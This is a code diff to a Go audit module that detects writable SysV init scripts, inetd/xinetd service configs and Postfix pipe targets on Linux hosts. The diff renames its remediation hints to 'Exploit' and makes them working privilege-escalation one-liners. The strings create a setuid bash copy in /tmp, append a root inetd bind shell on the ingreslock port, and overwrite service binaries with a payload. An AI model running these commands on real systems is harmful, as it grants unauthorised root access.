@@ -1,4 +1,4 @@
-// Package sysvinit implements check T-24: writable SysV init scripts and
+// Package sysvinit implements check T-21: writable SysV init scripts and
 // inetd/xinetd service configuration and target programs.
 //
 // On a systemd host, systemd-sysv-generator turns every /etc/init.d LSB script
@@ -34,7 +34,11 @@
 // ignored. With no inetd/xinetd
 // process running the configuration is inert and reported LOW.
 //
-// Documentation: docs/T-24-sysv-inetd-services.md
+// A fourth surface (postfix.go) covers Postfix master.cf `pipe` transports, which
+// run an argv script as their user= attribute on mail delivery: a writable such
+// script is code execution as that user. See postfix.go for the details.
+//
+// Documentation: docs/T-21-sysv-inetd-services.md
 package sysvinit
 
 import (
@@ -68,6 +72,7 @@ func scan(t probe.Target) (bool, string) {
 	findings = append(findings, scanInitd(t)...)
 	findings = append(findings, scanInetd(t)...)
 	findings = append(findings, scanXinetd(t)...)
+	findings = append(findings, scanPostfix(t)...)
 
 	sort.Slice(findings, func(i, j int) bool {
 		if findings[i].Path != findings[j].Path {
@@ -109,7 +114,7 @@ func scanInitd(t probe.Target) []probe.Finding {
 		if shadowed {
 			finding.Sev = probe.SevLow
 		}
-		finding.Command = "echo 'cp /bin/bash /tmp/rb; chmod +s /tmp/rb' >> " + p + "   # then start/restart the service (or wait for boot): /tmp/rb -p"
+		finding.Exploit = "echo 'cp /bin/bash /tmp/rb; chmod +s /tmp/rb' >> " + p + "   # then start/restart the service (or wait for boot): /tmp/rb -p"
 		findings = append(findings, finding)
 	}
 	return findings
@@ -131,7 +136,7 @@ func scanInetd(t probe.Target) []probe.Finding {
 			continue
 		}
 		if finding, writable := t.Writable(perm, "rewrite an inetd service line to run an arbitrary program (typically as root) on connection, after the next inetd reload (SIGHUP), restart or boot"); writable {
-			finding.Command = "edit " + f + " to point a service at your payload; inetd runs it as the configured user on connection once it re-reads the file"
+			finding.Exploit = "echo 'ingreslock stream tcp nowait root /bin/sh sh -i' >> " + f + "   # inetd spawns a root shell on the ingreslock port after reload/restart"
 			findings = append(findings, inertUnless(t, finding, "inetd"))
 		}
 		if content, err := t.Read(f); err == nil {
@@ -620,7 +625,7 @@ func scanXinetd(t probe.Target) []probe.Finding {
 	layout := xinetdConfig(t)
 	for _, d := range layout.dirs {
 		if finding, ok := t.CanCreateIn(d, "root", "drop a new xinetd service (user = root) that runs an arbitrary program on connection, after the next xinetd reload (SIGHUP), restart or boot"); ok {
-			finding.Command = "write " + path.Join(d, "evil") + " (no dot in the name) defining a service with user = root and server = /path/to/payload"
+			finding.Exploit = "write " + path.Join(d, "evil") + " (no dot in the name) defining a service with user = root and server = /path/to/payload"
 			findings = append(findings, inertUnless(t, finding, "xinetd"))
 		}
 	}
@@ -634,7 +639,7 @@ func scanXinetd(t probe.Target) []probe.Finding {
 			effect = "rewrite this root xinetd service to run an arbitrary program as root on connection, after the next xinetd reload (SIGHUP), restart or boot"
 		}
 		if finding, writable := t.Writable(perm, effect); writable {
-			finding.Command = "edit " + f + " to set server = /path/to/payload (user = root for a root shell)"
+			finding.Exploit = "edit " + f + " to set server = /path/to/payload (user = root for a root shell)"
 			findings = append(findings, inertUnless(t, finding, "xinetd"))
 		}
 	}
@@ -760,16 +765,16 @@ func checkSuperTarget(t probe.Target, daemon, svcName, cfgPath, victim, target s
 	effect := fmt.Sprintf("is executed by %s service %s (%s) as %s on incoming connection", daemon, svcName, cfgPath, victim)
 	if f, writable := t.WritableFor(perm, victim, effect); writable {
 		if isScript(t, target) {
-			f.Command = fmt.Sprintf("echo 'cp /bin/bash /tmp/rb; chmod +s /tmp/rb' >> %s   # connect to the %s %s port to trigger as %s", target, daemon, svcName, victim)
+			f.Exploit = fmt.Sprintf("echo 'cp /bin/bash /tmp/rb; chmod +s /tmp/rb' >> %s   # connect to the %s %s port to trigger as %s", target, daemon, svcName, victim)
 		} else {
 			// Appending shell text to a compiled binary never runs; overwrite it.
-			f.Command = fmt.Sprintf("cp /path/to/payload %s   # overwrite the binary, then connect to the %s %s port to trigger as %s", target, daemon, svcName, victim)
+			f.Exploit = fmt.Sprintf("cp /path/to/payload %s   # overwrite the binary, then connect to the %s %s port to trigger as %s", target, daemon, svcName, victim)
 		}
 		return []probe.Finding{inertUnless(t, f, daemon)}
 	}
 	repEffect := fmt.Sprintf("is executed by %s service %s (%s) as %s on incoming connection; replace it via its writable directory", daemon, svcName, cfgPath, victim)
 	if f, rep := t.ReplaceableFor(target, victim, repEffect); rep {
-		f.Command = fmt.Sprintf("mv %s %s.bak && cp /path/to/payload %s && chmod +x %s   # connect to the %s %s port to trigger as %s", target, target, target, target, daemon, svcName, victim)
+		f.Exploit = fmt.Sprintf("mv %s %s.bak && cp /path/to/payload %s && chmod +x %s   # connect to the %s %s port to trigger as %s", target, target, target, target, daemon, svcName, victim)
 		return []probe.Finding{inertUnless(t, f, daemon)}
 	}
 	return nil
